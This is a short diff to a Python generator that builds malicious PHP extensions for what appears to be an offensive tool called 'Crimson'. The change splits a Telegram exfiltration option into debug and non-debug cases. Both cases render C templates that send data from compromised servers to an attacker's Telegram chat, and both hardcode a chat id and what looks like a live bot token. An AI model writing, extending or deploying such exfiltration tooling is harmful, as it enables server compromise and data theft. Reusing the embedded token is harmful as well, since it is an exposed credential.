@@ -127,15 +127,22 @@ def generate_extension():
         extra_includes = ''
         # if we want to use exfiltration functionality,
         match exfil:
-            case 'telegram':
+            case 'telegram_debug':
                 function_required = render_template('php_extensions/https/https_function_telegram_debug.c')
                 extra_functionality = render_template(
-                    'php_extensions/https/https_call_telegram.c', 
-                    message='Hello from Crimson!', 
+                    'php_extensions/https/https_call_telegram.c',
                     telegram_chat_id='684358481', 
                     telegram_bot_token='bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
                 )
                 extra_includes = render_template('php_extensions/https/https_base_debug.c', exfil_method = function_required)
+            case 'telegram':
+                function_required = render_template('php_extensions/https/https_function_telegram.c')
+                extra_functionality = render_template(
+                    'php_extensions/https/https_call_telegram.c',
+                    telegram_chat_id='684358481', 
+                    telegram_bot_token='bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
+                )
+                extra_includes = render_template('php_extensions/https/https_base.c', exfil_method = function_required)
             case _:
                 # TODO: Just create a simple extension
                 pass
